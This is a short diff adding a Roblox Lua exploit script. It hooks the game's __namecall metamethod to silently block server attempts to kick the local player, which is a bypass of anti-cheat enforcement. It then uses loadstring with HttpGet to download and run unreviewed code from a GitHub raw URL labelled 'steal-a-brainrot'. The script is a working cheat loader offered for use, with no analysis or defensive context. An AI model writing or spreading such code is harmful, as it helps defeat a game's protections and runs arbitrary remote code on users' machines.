@@ -1,0 +1,13 @@
+pcall(function()
+    local localPlayer = game:GetService("Players").LocalPlayer
+    local oldNamecall
+    oldNamecall = hookmetamethod(game, "__namecall", function(self, ...)
+        local method = getnamecallmethod()
+        if (method == "Kick" or method == "kick") and self == localPlayer and not checkcaller() then
+            return 
+        end
+        return oldNamecall(self, ...)
+    end)
+end)
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Dark-mm2s/steal-a-brainrot/refs/heads/main/KAWATAN"))()
